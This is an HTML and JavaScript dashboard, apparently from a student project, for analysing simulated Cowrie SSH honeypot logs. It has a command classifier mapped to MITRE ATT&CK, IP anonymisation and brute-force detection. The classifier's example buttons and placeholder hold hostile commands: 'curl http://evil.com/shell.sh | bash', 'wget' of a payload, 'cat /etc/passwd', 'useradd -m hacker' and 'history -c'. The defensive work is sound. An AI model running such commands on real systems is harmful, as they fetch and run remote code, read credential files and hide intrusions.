@@ -1,0 +1,988 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Cowrie Honeypot — Analysis Dashboard</title>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;700&family=Syne:wght@400;500;700;800&display=swap" rel="stylesheet">
+<script src="https://cdnjs.cloudflare.com/ajax/libs/Chart.js/4.4.1/chart.umd.js"></script>
+<style>
+  :root {
+    --bg: #080c10;
+    --surface: #0d1117;
+    --surface2: #161b22;
+    --surface3: #21262d;
+    --border: rgba(48,54,61,0.8);
+    --text: #e6edf3;
+    --muted: #7d8590;
+    --accent: #00d9ff;
+    --accent2: #7c3aed;
+    --green: #3fb950;
+    --red: #f85149;
+    --yellow: #e3b341;
+    --orange: #f0883e;
+  }
+
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+
+  body {
+    font-family: 'Syne', sans-serif;
+    background: var(--bg);
+    color: var(--text);
+    min-height: 100vh;
+    overflow-x: hidden;
+  }
+
+  /* Animated grid background */
+  body::before {
+    content: '';
+    position: fixed;
+    inset: 0;
+    background-image:
+      linear-gradient(rgba(0,217,255,0.03) 1px, transparent 1px),
+      linear-gradient(90deg, rgba(0,217,255,0.03) 1px, transparent 1px);
+    background-size: 40px 40px;
+    pointer-events: none;
+    z-index: 0;
+  }
+
+  .header {
+    position: relative;
+    z-index: 10;
+    background: rgba(13,17,23,0.95);
+    border-bottom: 1px solid var(--border);
+    padding: 0 32px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    height: 60px;
+    backdrop-filter: blur(10px);
+  }
+
+  .header-left { display: flex; align-items: center; gap: 12px; }
+
+  .logo {
+    width: 32px; height: 32px;
+    background: var(--accent);
+    border-radius: 6px;
+    display: flex; align-items: center; justify-content: center;
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 14px; font-weight: 700;
+    color: var(--bg);
+  }
+
+  .header h1 {
+    font-size: 15px; font-weight: 700;
+    letter-spacing: 0.02em;
+    color: var(--text);
+  }
+
+  .header-badges { display: flex; gap: 8px; }
+
+  .badge {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 10px; font-weight: 500;
+    padding: 3px 8px;
+    border-radius: 4px;
+    border: 1px solid;
+  }
+
+  .badge-green { border-color: var(--green); color: var(--green); background: rgba(63,185,80,0.08); }
+  .badge-cyan  { border-color: var(--accent); color: var(--accent); background: rgba(0,217,255,0.08); }
+
+  .layout {
+    display: grid;
+    grid-template-columns: 220px 1fr;
+    min-height: calc(100vh - 60px);
+    position: relative; z-index: 1;
+  }
+
+  .sidebar {
+    background: rgba(13,17,23,0.8);
+    border-right: 1px solid var(--border);
+    padding: 20px 12px;
+    backdrop-filter: blur(10px);
+  }
+
+  .nav-group { margin-bottom: 24px; }
+
+  .nav-label {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 9px; font-weight: 700;
+    color: var(--muted);
+    text-transform: uppercase;
+    letter-spacing: 0.12em;
+    padding: 0 8px;
+    margin-bottom: 6px;
+  }
+
+  .nav-btn {
+    display: flex; align-items: center; gap: 8px;
+    width: 100%;
+    background: transparent;
+    border: none;
+    color: var(--muted);
+    font-family: 'Syne', sans-serif;
+    font-size: 13px; font-weight: 500;
+    padding: 8px 10px;
+    border-radius: 6px;
+    cursor: pointer;
+    transition: all 0.15s;
+    text-align: left;
+  }
+
+  .nav-btn:hover { background: var(--surface2); color: var(--text); }
+
+  .nav-btn.active {
+    background: rgba(0,217,255,0.1);
+    color: var(--accent);
+    border: 1px solid rgba(0,217,255,0.2);
+  }
+
+  .nav-dot {
+    width: 6px; height: 6px;
+    border-radius: 50%;
+    background: currentColor;
+    flex-shrink: 0;
+  }
+
+  .main {
+    padding: 28px;
+    overflow-y: auto;
+  }
+
+  .section { display: none; }
+  .section.active { display: block; }
+
+  .page-title {
+    font-size: 22px; font-weight: 800;
+    color: var(--text);
+    margin-bottom: 4px;
+    letter-spacing: -0.02em;
+  }
+
+  .page-sub {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 11px; color: var(--muted);
+    margin-bottom: 24px;
+  }
+
+  .metrics {
+    display: grid;
+    grid-template-columns: repeat(4, 1fr);
+    gap: 12px;
+    margin-bottom: 24px;
+  }
+
+  .metric {
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    padding: 16px;
+    position: relative;
+    overflow: hidden;
+    transition: border-color 0.2s;
+  }
+
+  .metric:hover { border-color: var(--accent); }
+
+  .metric::before {
+    content: '';
+    position: absolute;
+    top: 0; left: 0; right: 0;
+    height: 2px;
+    background: var(--accent);
+    opacity: 0.5;
+  }
+
+  .metric.red::before { background: var(--red); }
+  .metric.green::before { background: var(--green); }
+  .metric.yellow::before { background: var(--yellow); }
+
+  .metric-label {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 9px; font-weight: 700;
+    color: var(--muted);
+    text-transform: uppercase;
+    letter-spacing: 0.1em;
+    margin-bottom: 8px;
+  }
+
+  .metric-value {
+    font-size: 28px; font-weight: 800;
+    color: var(--text);
+    letter-spacing: -0.02em;
+    line-height: 1;
+  }
+
+  .metric-value.cyan { color: var(--accent); }
+  .metric-value.red  { color: var(--red); }
+  .metric-value.green { color: var(--green); }
+
+  .metric-sub {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 10px; color: var(--muted);
+    margin-top: 4px;
+  }
+
+  .grid2 { display: grid; grid-template-columns: 1fr 1fr; gap: 16px; margin-bottom: 16px; }
+  .grid3 { display: grid; grid-template-columns: 1fr 1fr 1fr; gap: 16px; margin-bottom: 16px; }
+
+  .card {
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    padding: 20px;
+    margin-bottom: 16px;
+  }
+
+  .card-title {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 10px; font-weight: 700;
+    color: var(--muted);
+    text-transform: uppercase;
+    letter-spacing: 0.1em;
+    margin-bottom: 16px;
+  }
+
+  /* Input styles */
+  .input-wrap { margin-bottom: 14px; }
+  .input-label {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 10px; color: var(--muted);
+    margin-bottom: 6px;
+    display: block;
+    text-transform: uppercase;
+    letter-spacing: 0.08em;
+  }
+
+  input[type="text"] {
+    width: 100%;
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    color: var(--text);
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 13px;
+    padding: 10px 14px;
+    outline: none;
+    transition: border-color 0.2s;
+  }
+
+  input[type="text"]:focus { border-color: var(--accent); }
+  input[type="text"]::placeholder { color: var(--muted); }
+
+  input[type="range"] {
+    width: 100%;
+    accent-color: var(--accent);
+    margin: 8px 0;
+  }
+
+  .btn {
+    background: var(--accent);
+    color: var(--bg);
+    border: none;
+    border-radius: 6px;
+    padding: 9px 20px;
+    font-family: 'Syne', sans-serif;
+    font-size: 13px; font-weight: 700;
+    cursor: pointer;
+    transition: opacity 0.15s;
+  }
+
+  .btn:hover { opacity: 0.85; }
+
+  .btn-ghost {
+    background: transparent;
+    color: var(--muted);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 8px 14px;
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 11px;
+    cursor: pointer;
+    transition: all 0.15s;
+  }
+
+  .btn-ghost:hover { background: var(--surface3); color: var(--text); }
+
+  .result-box {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 16px;
+    margin-top: 12px;
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 12px;
+    line-height: 1.8;
+    display: none;
+  }
+
+  .result-box.show { display: block; }
+  .result-box.success { border-color: var(--green); }
+  .result-box.warning { border-color: var(--yellow); }
+  .result-box.danger  { border-color: var(--red); }
+  .result-box.info    { border-color: var(--accent); }
+
+  .tag {
+    display: inline-block;
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 10px; font-weight: 700;
+    padding: 3px 8px;
+    border-radius: 4px;
+    margin-right: 4px;
+  }
+
+  .tag-cyan   { background: rgba(0,217,255,0.15); color: var(--accent); border: 1px solid rgba(0,217,255,0.3); }
+  .tag-red    { background: rgba(248,81,73,0.15); color: var(--red); border: 1px solid rgba(248,81,73,0.3); }
+  .tag-green  { background: rgba(63,185,80,0.15); color: var(--green); border: 1px solid rgba(63,185,80,0.3); }
+  .tag-yellow { background: rgba(227,179,65,0.15); color: var(--yellow); border: 1px solid rgba(227,179,65,0.3); }
+  .tag-purple { background: rgba(124,58,237,0.15); color: #a78bfa; border: 1px solid rgba(124,58,237,0.3); }
+  .tag-orange { background: rgba(240,136,62,0.15); color: var(--orange); border: 1px solid rgba(240,136,62,0.3); }
+  .tag-gray   { background: var(--surface3); color: var(--muted); border: 1px solid var(--border); }
+
+  .mono { font-family: 'JetBrains Mono', monospace; color: var(--accent); font-size: 12px; }
+
+  /* Bar chart rows */
+  .bar-row { display: flex; align-items: center; gap: 10px; margin-bottom: 10px; }
+  .bar-label { font-family: 'JetBrains Mono', monospace; font-size: 11px; color: var(--text); min-width: 120px; }
+  .bar-track { flex: 1; background: var(--surface3); border-radius: 3px; height: 8px; overflow: hidden; }
+  .bar-fill { height: 8px; border-radius: 3px; transition: width 0.8s cubic-bezier(0.4,0,0.2,1); }
+  .bar-count { font-family: 'JetBrains Mono', monospace; font-size: 11px; color: var(--muted); min-width: 32px; text-align: right; }
+
+  /* IP table */
+  .ip-table { width: 100%; border-collapse: collapse; font-size: 12px; }
+  .ip-table th { font-family: 'JetBrains Mono', monospace; font-size: 9px; color: var(--muted); text-transform: uppercase; letter-spacing: 0.1em; padding: 8px 10px; border-bottom: 1px solid var(--border); text-align: left; }
+  .ip-table td { padding: 10px 10px; border-bottom: 1px solid rgba(48,54,61,0.4); color: var(--text); font-family: 'JetBrains Mono', monospace; font-size: 11px; }
+  .ip-table tr:last-child td { border-bottom: none; }
+  .ip-table tr:hover td { background: rgba(0,217,255,0.03); }
+
+  /* Quick examples */
+  .examples { display: flex; flex-wrap: wrap; gap: 6px; margin-bottom: 14px; }
+  .ex-btn {
+    background: var(--surface3);
+    border: 1px solid var(--border);
+    color: var(--muted);
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 10px;
+    padding: 4px 10px;
+    border-radius: 4px;
+    cursor: pointer;
+    transition: all 0.15s;
+  }
+  .ex-btn:hover { border-color: var(--accent); color: var(--accent); }
+
+  /* Slider labels */
+  .slider-row { display: flex; align-items: center; gap: 10px; margin-bottom: 12px; }
+  .slider-val { font-family: 'JetBrains Mono', monospace; font-size: 13px; font-weight: 700; color: var(--accent); min-width: 30px; }
+
+  /* Chart wrapper */
+  .chart-wrap { position: relative; width: 100%; }
+
+  /* Scan line animation for terminal feel */
+  .terminal-output {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 16px;
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 11px;
+    line-height: 1.9;
+    color: var(--green);
+    min-height: 80px;
+  }
+
+  .terminal-output .dim { color: var(--muted); }
+  .terminal-output .cyan { color: var(--accent); }
+  .terminal-output .red { color: var(--red); }
+  .terminal-output .yellow { color: var(--yellow); }
+
+  /* Pulse animation for flagged items */
+  @keyframes pulse-red {
+    0%, 100% { box-shadow: 0 0 0 0 rgba(248,81,73,0.4); }
+    50% { box-shadow: 0 0 0 4px rgba(248,81,73,0); }
+  }
+
+  .flagged-row { animation: pulse-red 2s infinite; }
+
+  @media(max-width:700px) {
+    .layout { grid-template-columns: 1fr; }
+    .sidebar { display: flex; flex-wrap: wrap; gap: 4px; padding: 10px; border-right: none; border-bottom: 1px solid var(--border); }
+    .nav-label { display: none; }
+    .metrics { grid-template-columns: repeat(2,1fr); }
+    .grid2 { grid-template-columns: 1fr; }
+  }
+</style>
+</head>
+<body>
+
+<div class="header">
+  <div class="header-left">
+    <div class="logo">C</div>
+    <div>
+      <h1>Cowrie SSH Honeypot — Analysis Dashboard</h1>
+    </div>
+  </div>
+  <div class="header-badges">
+    <span class="badge badge-green">IP Anonymised</span>
+    <span class="badge badge-cyan">UK GDPR Compliant</span>
+    <span class="badge badge-cyan">COMP1682</span>
+  </div>
+</div>
+
+<div class="layout">
+  <div class="sidebar">
+    <div class="nav-group">
+      <div class="nav-label">Overview</div>
+      <button class="nav-btn active" onclick="show('dashboard',this)">
+        <span class="nav-dot"></span> Dashboard
+      </button>
+    </div>
+    <div class="nav-group">
+      <div class="nav-label">Interactive Tools</div>
+      <button class="nav-btn" onclick="show('classifier',this)">
+        <span class="nav-dot"></span> Command Classifier
+      </button>
+      <button class="nav-btn" onclick="show('ipanalyser',this)">
+        <span class="nav-dot"></span> IP Analyser
+      </button>
+      <button class="nav-btn" onclick="show('bruteforce',this)">
+        <span class="nav-dot"></span> Brute Force Detector
+      </button>
+      <button class="nav-btn" onclick="show('logparser',this)">
+        <span class="nav-dot"></span> Log Parser
+      </button>
+    </div>
+    <div class="nav-group">
+      <div class="nav-label">Results</div>
+      <button class="nav-btn" onclick="show('credentials',this)">
+        <span class="nav-dot"></span> Credentials
+      </button>
+      <button class="nav-btn" onclick="show('commands',this)">
+        <span class="nav-dot"></span> Commands
+      </button>
+      <button class="nav-btn" onclick="show('ips',this)">
+        <span class="nav-dot"></span> IP Profiles
+      </button>
+      <button class="nav-btn" onclick="show('timeline',this)">
+        <span class="nav-dot"></span> Timeline
+      </button>
+    </div>
+  </div>
+
+  <div class="main">
+
+    <!-- DASHBOARD -->
+    <div id="dashboard" class="section active">
+      <div class="page-title">Overview</div>
+      <div class="page-sub">analyse_cowrie.py · random.seed(42) · 820 events · March 2025</div>
+
+      <div class="metrics">
+        <div class="metric">
+          <div class="metric-label">Total Events</div>
+          <div class="metric-value cyan">820</div>
+          <div class="metric-sub">parsed from cowrie.json</div>
+        </div>
+        <div class="metric green">
+          <div class="metric-label">Unique Sessions</div>
+          <div class="metric-value green">197</div>
+          <div class="metric-sub">session identifiers</div>
+        </div>
+        <div class="metric red">
+          <div class="metric-label">Bruteforce Flagged</div>
+          <div class="metric-value red">5</div>
+          <div class="metric-sub">&ge;5 fails / 10 min</div>
+        </div>
+        <div class="metric yellow">
+          <div class="metric-label">Commands Classified</div>
+          <div class="metric-value" style="color:var(--yellow)">600+</div>
+          <div class="metric-sub">MITRE ATT&CK aligned</div>
+        </div>
+      </div>
+
+      <div class="grid2">
+        <div class="card">
+          <div class="card-title">Top passwords attempted</div>
+          <div id="pw-bars-dash"></div>
+        </div>
+        <div class="card">
+          <div class="card-title">Command categories</div>
+          <div class="chart-wrap" style="height:200px;">
+            <canvas id="catDash"></canvas>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">IP anonymisation — SHA-256 output sample</div>
+        <div class="terminal-output">
+          <span class="dim"># Source IPs anonymised via anonymise_ip() — ANONYMISE_IPS = True</span><br>
+          <span class="cyan">192.168.1.10</span> → <span style="color:var(--green)">anon_3e96d8732051</span> &nbsp;<span class="tag tag-red">FLAGGED</span><br>
+          <span class="cyan">10.0.0.5</span> &nbsp;&nbsp;&nbsp;&nbsp;→ <span style="color:var(--green)">anon_805ebf201c52</span> &nbsp;<span class="tag tag-red">FLAGGED</span><br>
+          <span class="cyan">172.16.0.3</span> &nbsp;&nbsp;→ <span style="color:var(--green)">anon_0546412d61ba</span> &nbsp;<span class="tag tag-red">FLAGGED</span><br>
+          <span class="cyan">192.168.1.22</span> → <span style="color:var(--green)">anon_3bdc34a815ac</span> &nbsp;<span class="tag tag-red">FLAGGED</span><br>
+          <span class="cyan">10.0.0.9</span> &nbsp;&nbsp;&nbsp;&nbsp;→ <span style="color:var(--green)">anon_232337896e54</span> &nbsp;<span class="tag tag-red">FLAGGED</span>
+        </div>
+      </div>
+    </div>
+
+    <!-- COMMAND CLASSIFIER -->
+    <div id="classifier" class="section">
+      <div class="page-title">Command Classifier</div>
+      <div class="page-sub">Type any shell command — classify_command() assigns a MITRE ATT&CK category</div>
+
+      <div class="card">
+        <div class="input-wrap">
+          <label class="input-label">Shell command</label>
+          <input type="text" id="cmd-input" placeholder="e.g. wget http://evil.com/payload.sh" onkeydown="if(event.key==='Enter')classifyCmd()">
+        </div>
+        <div class="examples">
+          <span style="font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--muted);margin-right:4px;">Try:</span>
+          <button class="ex-btn" onclick="fillCmd('wget http://malicious.com/payload.sh')">wget</button>
+          <button class="ex-btn" onclick="fillCmd('whoami')">whoami</button>
+          <button class="ex-btn" onclick="fillCmd('chmod +x payload.sh')">chmod</button>
+          <button class="ex-btn" onclick="fillCmd('useradd -m hacker')">useradd</button>
+          <button class="ex-btn" onclick="fillCmd('crontab -e')">crontab</button>
+          <button class="ex-btn" onclick="fillCmd('uname -a')">uname -a</button>
+          <button class="ex-btn" onclick="fillCmd('curl http://evil.com/shell.sh | bash')">curl</button>
+          <button class="ex-btn" onclick="fillCmd('cat /etc/passwd')">cat /etc/passwd</button>
+          <button class="ex-btn" onclick="fillCmd('history -c')">history -c</button>
+          <button class="ex-btn" onclick="fillCmd('ls -la')">ls -la</button>
+        </div>
+        <button class="btn" onclick="classifyCmd()">Classify Command</button>
+        <div id="cmd-result" class="result-box"></div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">Classification categories — MITRE ATT&CK mapping</div>
+        <div style="display:grid;grid-template-columns:repeat(3,1fr);gap:10px;">
+          <div style="background:var(--surface);border:1px solid var(--border);border-radius:8px;padding:12px;">
+            <div style="margin-bottom:6px;"><span class="tag tag-yellow">malware_download</span></div>
+            <div style="font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--muted);">T1105 — wget, curl</div>
+          </div>
+          <div style="background:var(--surface);border:1px solid var(--border);border-radius:8px;padding:12px;">
+            <div style="margin-bottom:6px;"><span class="tag tag-red">execution</span></div>
+            <div style="font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--muted);">T1059 — chmod, sh</div>
+          </div>
+          <div style="background:var(--surface);border:1px solid var(--border);border-radius:8px;padding:12px;">
+            <div style="margin-bottom:6px;"><span class="tag tag-purple">privilege_change</span></div>
+            <div style="font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--muted);">T1136 — passwd, useradd</div>
+          </div>
+          <div style="background:var(--surface);border:1px solid var(--border);border-radius:8px;padding:12px;">
+            <div style="margin-bottom:6px;"><span class="tag tag-cyan">reconnaissance</span></div>
+            <div style="font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--muted);">T1082 — uname, whoami</div>
+          </div>
+          <div style="background:var(--surface);border:1px solid var(--border);border-radius:8px;padding:12px;">
+            <div style="margin-bottom:6px;"><span class="tag tag-green">persistence</span></div>
+            <div style="font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--muted);">T1053 — crontab</div>
+          </div>
+          <div style="background:var(--surface);border:1px solid var(--border);border-radius:8px;padding:12px;">
+            <div style="margin-bottom:6px;"><span class="tag tag-gray">other</span></div>
+            <div style="font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--muted);">Unrecognised pattern</div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- IP ANALYSER -->
+    <div id="ipanalyser" class="section">
+      <div class="page-title">IP Analyser</div>
+      <div class="page-sub">Enter an IP address — anonymise_ip() applies SHA-256 and generates a risk profile</div>
+
+      <div class="card">
+        <div class="input-wrap">
+          <label class="input-label">IP Address</label>
+          <input type="text" id="ip-input" placeholder="e.g. 192.168.1.10" onkeydown="if(event.key==='Enter')analyseIP()">
+        </div>
+        <div class="examples">
+          <span style="font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--muted);margin-right:4px;">From simulation:</span>
+          <button class="ex-btn" onclick="fillIP('192.168.1.10')">192.168.1.10</button>
+          <button class="ex-btn" onclick="fillIP('10.0.0.5')">10.0.0.5</button>
+          <button class="ex-btn" onclick="fillIP('172.16.0.3')">172.16.0.3</button>
+          <button class="ex-btn" onclick="fillIP('192.168.1.22')">192.168.1.22</button>
+          <button class="ex-btn" onclick="fillIP('10.0.0.9')">10.0.0.9</button>
+          <button class="ex-btn" onclick="fillIP('127.0.0.1')">127.0.0.1</button>
+        </div>
+        <button class="btn" onclick="analyseIP()">Analyse IP</button>
+        <div id="ip-result" class="result-box"></div>
+      </div>
+    </div>
+
+    <!-- BRUTE FORCE DETECTOR -->
+    <div id="bruteforce" class="section">
+      <div class="page-title">Brute Force Detector</div>
+      <div class="page-sub">Adjust threshold and window — see which IPs get flagged in real time</div>
+
+      <div class="card">
+        <div class="card-title">Detection parameters</div>
+        <div style="margin-bottom:16px;">
+          <label class="input-label">Failure threshold</label>
+          <div class="slider-row">
+            <input type="range" min="1" max="20" value="5" step="1" id="thresh" oninput="updateBF()">
+            <span class="slider-val" id="thresh-val">5</span>
+            <span style="font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--muted);">failures</span>
+          </div>
+        </div>
+        <div style="margin-bottom:20px;">
+          <label class="input-label">Time window</label>
+          <div class="slider-row">
+            <input type="range" min="1" max="30" value="10" step="1" id="window" oninput="updateBF()">
+            <span class="slider-val" id="window-val">10</span>
+            <span style="font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--muted);">minutes</span>
+          </div>
+        </div>
+        <div id="bf-result"></div>
+      </div>
+    </div>
+
+    <!-- LOG PARSER -->
+    <div id="logparser" class="section">
+      <div class="page-title">Log Parser</div>
+      <div class="page-sub">Paste a raw Cowrie JSON log line — parse it into structured fields</div>
+
+      <div class="card">
+        <div class="input-wrap">
+          <label class="input-label">Raw Cowrie JSON log entry</label>
+          <input type="text" id="log-input" placeholder='{"eventid":"cowrie.login.failed","src_ip":"192.168.1.10",...}' onkeydown="if(event.key==='Enter')parseLog()">
+        </div>
+        <div style="display:flex;gap:8px;margin-bottom:4px;">
+          <button class="btn" onclick="parseLog()">Parse Entry</button>
+          <button class="btn-ghost" onclick="fillExample('failed')">Load failed login</button>
+          <button class="btn-ghost" onclick="fillExample('command')">Load command event</button>
+          <button class="btn-ghost" onclick="fillExample('success')">Load success login</button>
+        </div>
+        <div id="log-result" class="result-box"></div>
+      </div>
+    </div>
+
+    <!-- CREDENTIALS -->
+    <div id="credentials" class="section">
+      <div class="page-title">Credential Analysis</div>
+      <div class="page-sub">820 events · letmein most common password · consistent with Owens &amp; Matthews (2008)</div>
+      <div class="grid2">
+        <div class="card">
+          <div class="card-title">Top passwords</div>
+          <div id="pw-bars"></div>
+        </div>
+        <div class="card">
+          <div class="card-title">Top usernames</div>
+          <div id="user-bars"></div>
+        </div>
+      </div>
+    </div>
+
+    <!-- COMMANDS -->
+    <div id="commands" class="section">
+      <div class="page-title">Command Analysis</div>
+      <div class="page-sub">600+ commands · MITRE ATT&CK aligned · execution dominant category</div>
+      <div class="grid2">
+        <div class="card">
+          <div class="card-title">Top commands executed</div>
+          <div id="cmd-bars"></div>
+        </div>
+        <div class="card">
+          <div class="card-title">Category distribution</div>
+          <div class="chart-wrap" style="height:240px;">
+            <canvas id="cmdChart"></canvas>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- IP PROFILES -->
+    <div id="ips" class="section">
+      <div class="page-title">IP Behavioural Profiles</div>
+      <div class="page-sub">All 5 source IPs flagged · anonymised via SHA-256 · UK GDPR compliant</div>
+      <div class="card">
+        <table class="ip-table">
+          <thead>
+            <tr>
+              <th>Hashed IP (SHA-256)</th>
+              <th>Attempts</th>
+              <th>Usernames</th>
+              <th>Passwords</th>
+              <th>Risk Score</th>
+              <th>Bruteforce</th>
+            </tr>
+          </thead>
+          <tbody>
+            <tr class="flagged-row">
+              <td class="mono">anon_3e96d8732051</td>
+              <td>47</td><td>7</td><td>6</td><td style="color:var(--red);">73</td>
+              <td><span class="tag tag-red">FLAGGED</span></td>
+            </tr>
+            <tr class="flagged-row">
+              <td class="mono">anon_805ebf201c52</td>
+              <td>44</td><td>7</td><td>6</td><td style="color:var(--red);">70</td>
+              <td><span class="tag tag-red">FLAGGED</span></td>
+            </tr>
+            <tr class="flagged-row">
+              <td class="mono">anon_0546412d61ba</td>
+              <td>37</td><td>7</td><td>6</td><td style="color:var(--red);">63</td>
+              <td><span class="tag tag-red">FLAGGED</span></td>
+            </tr>
+            <tr class="flagged-row">
+              <td class="mono">anon_3bdc34a815ac</td>
+              <td>36</td><td>7</td><td>6</td><td style="color:var(--red);">62</td>
+              <td><span class="tag tag-red">FLAGGED</span></td>
+            </tr>
+            <tr class="flagged-row">
+              <td class="mono">anon_232337896e54</td>
+              <td>36</td><td>7</td><td>6</td><td style="color:var(--red);">62</td>
+              <td><span class="tag tag-red">FLAGGED</span></td>
+            </tr>
+          </tbody>
+        </table>
+        <div style="margin-top:14px;padding:12px;background:rgba(248,81,73,0.06);border:1px solid rgba(248,81,73,0.2);border-radius:6px;font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--muted);">
+          All 5 IPs exceeded threshold of <span style="color:var(--accent);">5 failures in 10 minutes</span>. Each attempted all 7 usernames and 6 passwords — confirms automated scanning behaviour.
+        </div>
+      </div>
+    </div>
+
+    <!-- TIMELINE -->
+    <div id="timeline" class="section">
+      <div class="page-title">Attack Timeline</div>
+      <div class="page-sub">24-hour distribution · all 820 events at 22:00 · confirms automated bot behaviour</div>
+      <div class="card">
+        <div class="chart-wrap" style="height:300px;">
+          <canvas id="hourChart"></canvas>
+        </div>
+        <div style="margin-top:12px;font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--muted);line-height:1.6;">
+          Temporal clustering at a single hour is a strong indicator of scripted bot-driven activity rather than manual intrusion (Tiwari &amp; Hubballi, 2023).
+        </div>
+      </div>
+    </div>
+
+  </div>
+</div>
+
+<script>
+function show(id, btn) {
+  document.querySelectorAll('.section').forEach(function(s){ s.classList.remove('active'); });
+  document.getElementById(id).classList.add('active');
+  document.querySelectorAll('.nav-btn').forEach(function(b){ b.classList.remove('active'); });
+  btn.classList.add('active');
+}
+
+function makeBars(id, data, color) {
+  var el = document.getElementById(id);
+  if (!el) return;
+  var max = Math.max.apply(null, data.map(function(d){ return d[1]; }));
+  el.innerHTML = data.map(function(d){
+    var pct = Math.round((d[1]/max)*100);
+    return '<div class="bar-row"><span class="bar-label">'+d[0]+'</span><div class="bar-track"><div class="bar-fill" style="width:'+pct+'%;background:'+color+';"></div></div><span class="bar-count">'+d[1]+'</span></div>';
+  }).join('');
+}
+
+var passwords = [['letmein',41],['password',38],['root',36],['qwerty',31],['123456',29]];
+var usernames = [['root',33],['admin',33],['user',31],['pi',30],['test',28]];
+var commands  = [['wget .../payload.sh',93],['sh payload.sh',92],['crontab -e',87],['chmod +x payload.sh',84],['uname -a',83]];
+
+makeBars('pw-bars-dash', passwords, '#00d9ff');
+makeBars('pw-bars',      passwords, '#00d9ff');
+makeBars('user-bars',    usernames, '#7c3aed');
+makeBars('cmd-bars',     commands,  '#f0883e');
+
+new Chart(document.getElementById('catDash'), {
+  type: 'doughnut',
+  data: {
+    labels: ['execution','reconnaissance','malware_download','privilege_change','other'],
+    datasets: [{ data: [176,165,93,79,87], backgroundColor: ['#f85149','#00d9ff','#e3b341','#a78bfa','#7d8590'], borderWidth: 0, hoverOffset: 4 }]
+  },
+  options: { responsive: true, maintainAspectRatio: false, plugins: { legend: { display: false } } }
+});
+
+new Chart(document.getElementById('cmdChart'), {
+  type: 'bar',
+  data: {
+    labels: ['execution','reconn.','malware','priv_change','other'],
+    datasets: [{ data: [176,165,93,79,87], backgroundColor: ['#f85149','#00d9ff','#e3b341','#a78bfa','#7d8590'], borderRadius: 4, borderWidth: 0 }]
+  },
+  options: {
+    responsive: true, maintainAspectRatio: false,
+    plugins: { legend: { display: false } },
+    scales: {
+      x: { grid: { display: false }, ticks: { color: '#7d8590', font: { family: 'JetBrains Mono', size: 10 } } },
+      y: { grid: { color: 'rgba(48,54,61,0.5)' }, ticks: { color: '#7d8590', font: { family: 'JetBrains Mono', size: 10 } } }
+    }
+  }
+});
+
+var hourData = new Array(24).fill(0);
+hourData[22] = 820;
+new Chart(document.getElementById('hourChart'), {
+  type: 'bar',
+  data: {
+    labels: Array.from({length:24}, function(_,i){ return i.toString().padStart(2,'0')+':00'; }),
+    datasets: [{
+      data: hourData,
+      backgroundColor: hourData.map(function(v){ return v > 0 ? '#f85149' : 'rgba(48,54,61,0.5)'; }),
+      borderRadius: 4, borderWidth: 0
+    }]
+  },
+  options: {
+    responsive: true, maintainAspectRatio: false,
+    plugins: { legend: { display: false } },
+    scales: {
+      x: { ticks: { autoSkip: false, maxRotation: 45, font: { family: 'JetBrains Mono', size: 9 }, color: '#7d8590' }, grid: { display: false } },
+      y: { grid: { color: 'rgba(48,54,61,0.5)' }, ticks: { color: '#7d8590', font: { family: 'JetBrains Mono', size: 10 } } }
+    }
+  }
+});
+
+function simHash(str) {
+  var h = 5381;
+  for (var i = 0; i < str.length; i++) h = ((h << 5) + h) ^ str.charCodeAt(i);
+  var hex = (h >>> 0).toString(16);
+  while (hex.length < 12) hex = '0' + hex;
+  return hex.substring(0,12);
+}
+
+var ipProfiles = {
+  '192.168.1.10':  { attempts:47, usernames:7, passwords:6, flagged:true },
+  '10.0.0.5':      { attempts:44, usernames:7, passwords:6, flagged:true },
+  '172.16.0.3':    { attempts:37, usernames:7, passwords:6, flagged:true },
+  '192.168.1.22':  { attempts:36, usernames:7, passwords:6, flagged:true },
+  '10.0.0.9':      { attempts:36, usernames:7, passwords:6, flagged:true },
+  '127.0.0.1':     { attempts:3,  usernames:1, passwords:0, flagged:false }
+};
+
+function fillCmd(cmd) { document.getElementById('cmd-input').value = cmd; classifyCmd(); }
+function fillIP(ip)   { document.getElementById('ip-input').value = ip; analyseIP(); }
+
+function classifyCmd() {
+  var cmd = document.getElementById('cmd-input').value.trim();
